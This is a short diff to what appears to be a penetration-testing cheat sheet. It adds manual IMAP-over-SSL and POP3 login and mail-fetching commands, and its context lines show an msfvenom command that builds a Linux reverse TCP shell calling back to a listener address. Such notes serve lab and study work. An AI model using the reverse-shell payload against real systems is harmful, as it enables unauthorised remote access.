@@ -222,3 +222,20 @@ nano/vi the file and copy paste in.
 ##### Linux x86
 
 `msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.11.0.105 LPORT=443 EXITFUNC=process -f js_le`
+
+### * Mail Servers
+***
+** Connecting to IMAPSSL server **
+`openssl s_client -connect target:993 -crlf`
+`LOGIN username password`
+`LIST "" *`
+`SELECT INBOX`
+`STATUS INBOX (MESSAGES)`
+`FETCH 1 ALL`
+
+** Connecting to POP3 server **
+`USER username`
+`PASS password`
+`LIST`
+`RETR number`
+
